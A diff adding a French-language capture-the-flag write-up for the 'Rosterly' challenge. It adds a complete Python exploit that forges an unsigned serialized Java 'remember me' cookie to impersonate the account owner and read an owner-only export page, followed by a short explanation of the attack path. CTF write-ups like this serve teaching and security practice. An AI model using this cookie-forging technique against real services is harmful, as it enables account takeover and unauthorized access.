@@ -65,6 +65,68 @@ Avec le cookie forgé (`email = d.whitlock@northline.example`), `/portal/exports
 python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com
 ```
 
+{% raw %}
+```python
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "Rosterly" (Hack The Holiday's 2026, HARD, 250 pts)
+---------------------------------------------------------------------------
+Le cookie "remember me" `rsto_keep` est un objet Java SERIALISE et NON SIGNE
+(com.rosterly.auth.RememberToken{ issuedAt:long, email:String }). Le serveur
+desserialise ce cookie et fait confiance au champ `email` pour identifier
+l'utilisateur. Il suffit de reecrire l'email dans les octets pour usurper le
+proprietaire du compte (Dana Whitlock) et lire la "run key" reservee a l'owner.
+
+Usage : python exploit.py https://<instance>.mystery-challenges...
+"""
+import sys, re, base64, random, string, requests
+
+BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://localhost"
+TARGET_EMAIL = "d.whitlock@northline.example"   # proprietaire (owner)
+
+def signup():
+    """Cree un compte lambda et renvoie le cookie rsto_keep (objet Java serialise)."""
+    s = requests.Session()
+    u = "u" + "".join(random.choices(string.ascii_lowercase + string.digits, k=7))
+    s.post(BASE + "/signup",
+           data={"name": "Test", "email": u + "@example.com", "password": "Passw0rd!123"},
+           allow_redirects=True, timeout=20)
+    return s.cookies.get("rsto_keep")
+
+def forge(orig_b64, new_email):
+    """Remplace la String email dans l'objet Java serialise (TC_STRING = 0x74,
+    suivi d'une longueur sur 2 octets big-endian, puis des octets UTF-8)."""
+    b = base64.b64decode(orig_b64)
+    # l'email d'origine est la derniere String de l'objet : on retrouve son prefixe
+    m = list(re.finditer(b"\x74(..)", b))           # 0x74 = TC_STRING
+    # on prend la derniere occurrence dont la longueur annoncee colle a la fin du buffer
+    for mm in reversed(m):
+        ln = int.from_bytes(mm.group(1), "big")
+        if mm.end() + ln == len(b):
+            prefix = b[:mm.start()]
+            e = new_email.encode()
+            return base64.b64encode(prefix + b"\x74" + len(e).to_bytes(2, "big") + e).decode()
+    raise RuntimeError("structure du token non reconnue")
+
+def main():
+    orig = signup()
+    print("[*] rsto_keep original :", orig[:48], "...")
+    tok = forge(orig, TARGET_EMAIL)
+    print("[*] rsto_keep forge (email =", TARGET_EMAIL, ") :", tok[:48], "...")
+
+    s = requests.Session()
+    s.cookies.set("rsto_keep", tok)
+    r = s.get(BASE + "/portal/exports", timeout=20)
+    print("[*] /portal/exports :", r.status_code, "len", len(r.text))
+    m = re.search(r"WEBVERSE\{[^}]+\}", r.text)
+    print("\n[+] FLAG :", m.group(0) if m else "(voir la section run key de /portal/exports)")
+
+if __name__ == "__main__":
+    main()
+```
+{% endraw %}
+
 ### Analyse
 
 **Le chemin d'attaque de A à Z.** On crée un compte lambda, ce qui nous donne un cookie « remember me » `rsto_keep` qui se révèle être un objet Java sérialisé en clair et non signé, contenant notre email. On identifie le propriétaire du compte (Dana Whitlock) et on déduit son adresse via le format d'email de l'annuaire. On réécrit alors, octet par octet, la chaîne `email` du cookie pour y mettre celle de l'owner, on renvoie ce cookie forgé, et le serveur, qui désérialise et fait confiance au champ, nous authentifie comme propriétaire. La page `/portal/exports`, réservée à l'owner, nous livre la run key : le flag.
